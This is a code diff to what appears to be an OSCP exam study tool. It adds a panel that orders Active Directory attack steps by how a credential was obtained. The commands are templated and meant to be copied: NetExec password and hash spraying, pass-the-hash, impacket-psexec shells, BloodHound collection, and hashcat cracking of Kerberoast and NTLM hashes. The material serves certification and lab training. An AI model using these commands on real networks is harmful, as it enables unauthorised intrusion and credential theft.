@@ -1193,6 +1193,143 @@ const AD_TAB_LABELS={
 /* The three service tabs are one branch of the AD loop, taken when the spray
    finds nothing that opens the next host - drawn as one numbered group. */
 const AD_BRANCH={label:'7 If spray fails',phases:['Standalone: Service Enumeration','Standalone: Web Attacks','Standalone: Service Exploitation']};
+/* 2026-12-22: "Cred from" pills on 6 Spray & Paths. How a credential was
+   obtained decides how it is used - the lessons from the OSCP B/C runs: a
+   given domain user is a key to enumeration, not a door; a local password
+   fails as a domain login and must be tried with --local-auth everywhere; a
+   hash is passed before it is cracked; a roast hash is nothing until it
+   cracks. Each origin lists its best use in order; the banner shows the
+   steps as substituted commands with a jump to the card. The pick lives on
+   the active cred (c.origin), else per box in localStorage. */
+const CRED_ORIGINS=[
+  {id:'briefing',label:'Given / assumed breach',kinds:[],
+   lesson:'A supplied domain user is valid everywhere and admin nowhere (OSCP B): it is a key to enumeration, not a door. Roast and read with it, then spray what you crack.',
+   steps:[
+    {card:'v3-ad-5',why:'policy first, then one pass at the DC and every host - valid? admin?',cmd:"nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --pass-pol"},
+    {card:'v3-ad-3',why:'kerberoast as this user - a cracked service account is usually local admin somewhere'},
+    {card:'v3-ad-4',why:'AS-REP roast the user list'},
+    {card:'v3-ad-1',why:'collect BloodHound as this user; mark it owned and read the path to DA',cmd:"bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip"},
+    {card:'v3-ad-15a',why:'SYSVOL and GPP as a domain user - free passwords when present'}]},
+  {id:'found-pw',label:'Found password (file / share / config)',kinds:[],
+   lesson:'OffSec reuses passwords across the set. A found password is tried as a domain login AND as a local one, on every host, before anything else.',
+   steps:[
+    {card:'v3-ad-5',why:'domain login on the DC and every host',cmd:"nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'"},
+    {card:'v3-ad-5',why:'the same pair as a LOCAL account (Administrator:December31 failed as domain, Pwn3d! local)',cmd:"nxc smb $DC_IP -u '<USER>' -p '<PASS>' --local-auth"},
+    {card:'v3-ad-5',why:'WinRM is a shell when SMB says only a valid login',cmd:"nxc winrm $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'"},
+    {card:'v3-ad-3',why:'if it is a domain user: roast as it'},
+    {card:'v3-ad-1',why:'collect BloodHound as it and mark it owned',cmd:"bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip"}]},
+  {id:'local-pw',label:'Local account password (SAM / AutoLogon)',kinds:[],scope:'local',
+   lesson:'A local password is reused across member machines far more often than it is a domain password (OSCP C: MS01 Administrator was local-only). Spray it with --local-auth; admin means dump and move.',
+   steps:[
+    {card:'v3-ad-5',why:'--local-auth on every internal host - Pwn3d! is a new box',cmd:"nxc smb $DC_IP -u '<USER>' -p '<PASS>' --local-auth"},
+    {card:'v3-ad-5',why:'also as a domain login, in case the same password is set on the domain account',cmd:"nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'"},
+    {card:'v3-ad-7',why:'admin somewhere: shell there and dump',cmd:"impacket-psexec '<USER>':'<PASS>'@$IP"},
+    {card:'v3-sa-postwin',why:'on the new box: SAM, LSA secrets, LSASS - every hash goes back into the spray'}]},
+  {id:'nt-hash',label:'NT hash (SAM / LSASS dump)',kinds:['ntlm','hash'],
+   lesson:'Pass the hash before you crack it. A dumped local Administrator hash opens MS02 or the DC over SMB and WinRM; cracking is a background job.',
+   steps:[
+    {card:'v3-ad-6',why:'PtH at the DC and every host, domain then local',cmd:"nxc smb $DC_IP -u '<USER>' -H '<NTHASH>' -d '<DOMAIN>'"},
+    {card:'v3-ad-6',why:'the same hash as a LOCAL account',cmd:"nxc smb $DC_IP -u '<USER>' -H '<NTHASH>' --local-auth"},
+    {card:'v3-ad-7',why:'Pwn3d!: shell with the hash',cmd:"impacket-psexec -hashes :'<NTHASH>' '<USER>'@$IP"},
+    {card:'v3-adx-0',why:'Kerberos-only targets: overpass-the-hash for a TGT'},
+    {card:'v3-ad-6',why:'crack in the background while you move',cmd:"hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt"}]},
+  {id:'roast-hash',label:'Kerberoast / AS-REP hash',kinds:['kerberoast','as-rep'],
+   lesson:'A roast hash is not a login until it cracks. Crack it with rockyou, then come back and pick "Cracked service account".',
+   steps:[
+    {card:'v3-ad-3',why:'Kerberoast TGS',cmd:"hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt"},
+    {card:'v3-ad-4',why:'AS-REP',cmd:"hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt"},
+    {card:'v3-ad-6',why:'rules when rockyou alone fails',cmd:"hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule"}]},
+  {id:'svc-account',label:'Cracked service account',kinds:[],
+   lesson:'A service account is usually local admin somewhere or holds an ACL right (OSCP B turned on one). Spray it, mark it owned, read the graph - the path to DA often skips MS02.',
+   steps:[
+    {card:'v3-ad-5',why:'valid where? admin where? - the DC first',cmd:"nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'"},
+    {card:'v3-ad-7',why:'WinRM / PsExec where it is admin',cmd:"nxc winrm $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'"},
+    {card:'v3-ad-newcred-loop',why:'mark it owned, re-collect, read the shortest path from owned'},
+    {card:'v3-ad-10',why:'GenericAll / WriteDACL from it'},
+    {card:'v3-ad-11',why:'delegation set on it or its host'}]},
+  {id:'gpp-laps',label:'GPP / LAPS / registry secret',kinds:[],
+   lesson:'A GPP or LAPS password is a LOCAL Administrator password on the machines the policy covers: spray it with --local-auth across the set, and as a domain login in case it was reused.',
+   steps:[
+    {card:'v3-ad-5',why:'local Administrator on every host',cmd:"nxc smb $DC_IP -u 'Administrator' -p '<PASS>' --local-auth"},
+    {card:'v3-ad-5',why:'and as a domain login',cmd:"nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'"},
+    {card:'v3-ad-15b',why:'LAPS: read every password your user may read'},
+    {card:'v3-ad-7',why:'admin: shell and dump',cmd:"impacket-psexec '<USER>':'<PASS>'@$IP"}]},
+  {id:'machine',label:'Machine account ($)',kinds:[],machine:true,
+   lesson:'Rarely a door on OSCP. A machine account reads LDAP like a user and matters when delegation or shadow credentials involve it.',
+   steps:[
+    {card:'v3-ad-11',why:'delegation on this computer'},
+    {card:'v3-ad-13',why:'shadow credentials against a target computer'},
+    {card:'v3-ad-1',why:'collect BloodHound with it when no user cred works',cmd:"bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip"}]}];
+const CREDORIGIN_KEY='oscp-atlas-credorigin';
+/* The origin a cred implies from its type (hash / roast / machine), else the
+   one picked for it, else the box's last pick. */
+function credOriginAuto(c){
+  if(!c)return '';
+  const k=credKind(c);
+  if((c.user||'').trim().endsWith('$')||lootScope(c)==='machine')return 'machine';
+  const byKind=CRED_ORIGINS.find(o=>o.kinds.includes(k));
+  if(byKind)return byKind.id;
+  return '';
+}
+function credOrigin(c){
+  if(c&&c.origin&&CRED_ORIGINS.some(o=>o.id===c.origin))return c.origin;
+  const auto=credOriginAuto(c);if(auto)return auto;
+  if(c&&lootScope(c)==='local')return 'local-pw';
+  try{return (JSON.parse(localStorage.getItem(CREDORIGIN_KEY)||'{}'))[boxTag()]||''}catch(e){return ''}
+}
+function setCredOrigin(c,id){
+  if(c){c.origin=id;save()}
+  try{const o=JSON.parse(localStorage.getItem(CREDORIGIN_KEY)||'{}');if(id)o[boxTag()]=id;else delete o[boxTag()];localStorage.setItem(CREDORIGIN_KEY,JSON.stringify(o))}catch(e){}
+}
+/* The pills and the yellow "best use" box for the Spray & Paths banner. */
+function credOriginBlock(w){
+  const cred=activeCred();
+  const picked=credOrigin(cred);
+  const wrap=el('div',null,'pb-origin');
+  const row=el('div',null,'pb-origin-row');
+  row.append(el('strong','Cred from','pb-host-label'));
+  for(const o of CRED_ORIGINS){
+    const b=el('button',o.label,'pb-btn pb-origin-pill'+(o.id===picked?' is-current':''));
+    b.type='button';b.dataset.origin=o.id;b.setAttribute('aria-pressed',String(o.id===picked));
+    b.onclick=()=>{setCredOrigin(cred,o.id===picked?'':o.id);renderAll()};
+    row.append(b);
+  }
+  wrap.append(row);
+  const o=CRED_ORIGINS.find(x=>x.id===picked);
+  if(!o){
+    wrap.append(el('div',cred?'Pick how you got '+(cred.user||'this cred')+': the order below changes with it.'
+                               :'Pick how you got the credential you are holding: the best order of use follows from it.','pb-origin-hint'));
+    return wrap;
+  }
+  const best=el('div',null,'pb-best');
+  best.append(el('div','BEST USE · '+o.label.toUpperCase()+(cred?' · '+(cred.user||''):''),'pb-best-head'));
+  best.append(el('div',o.lesson,'pb-best-lesson'));
+  const ol=el('ol',null,'pb-best-steps');
+  o.steps.forEach(st=>{
+    const item=data.find(i=>i.id===st.card);
+    const li=el('li',null,'pb-best-step');
+    const raw=st.cmd||(item&&item.commands&&item.commands[0]&&item.commands[0].cmd)||'';
+    const resolved=raw?sub(raw,cred,item,{noSpray:true}):'';
+    li.append(el('span',st.why,'pb-best-why'));
+    if(resolved){
+      const line=el('div',null,'pb-best-cmd');
+      line.append(el('code',resolved,'cmd-code'));
+      const cp=el('button','Copy','copy-btn');cp.type='button';
+      cp.onclick=(e)=>{e.stopPropagation();copyText(resolved,cp)};
+      line.append(cp);
+      li.append(line);
+    }
+    if(item){
+      const j=el('button',item.title.replace(/\s+[-—]\s+.*$/,'')+' →','pb-btn pb-link');j.type='button';
+      j.onclick=()=>jumpToCard(st.card);
+      li.append(j);
+    }
+    ol.append(li);
+  });
+  best.append(ol);
+  wrap.append(best);
+  return wrap;
+}
 /* A one-line banner over a tab's cards. go: a tab to switch to; links: cards
    (in any tab) to open. adOnly: only when this box is in the AD set. */
 const PHASE_BANNERS={
@@ -1200,7 +1337,7 @@ const PHASE_BANNERS={
      the pivot refs are not in a separate Reference tab any more. */
   'AD Set: 4 Pivot':{text:'Dual-homed host? Tunnel before you look for the next one. Ligolo first; chisel is the SOCKS fallback; the rest of the chains sit below.',portTip:true},
   'AD Set: 5 Find next host':{text:'Choose a host below. Run host checks against its selected IP; DC-only commands still use the recorded DC address. Card order is the order of checks on this host.',hostOrder:true},
-  'AD Set: 6 Spray & Paths':{text:'Spray every dumped credential and hash across every internal host first - then BloodHound paths.'},
+  'AD Set: 6 Spray & Paths':{text:'Spray every dumped credential and hash across every internal host first - then BloodHound paths.',credOrigin:true},
   'AD Set: 8 Move to next host':{text:'Loop: once you are on the new host, switch the workbook to it and go back to 2 Escalate.',
     go:['Standalone: Windows Privilege Escalation','↻ Back to 2 Escalate'],cls:'loop'},
   /* 2026-12-16: prereq = what a credential has to be for this tab, shown on
@@ -1251,6 +1388,7 @@ function renderPhaseBanner(checks,w){
     });
     if(hosts.length)kids.push(row);
   }
+  if(b.credOrigin)kids.push(credOriginBlock(w));
   if(b.portTip){
     const tip=el('details',null,'pb-port-tip');
     tip.append(el('summary','Tip · find the PID listening on a port'));
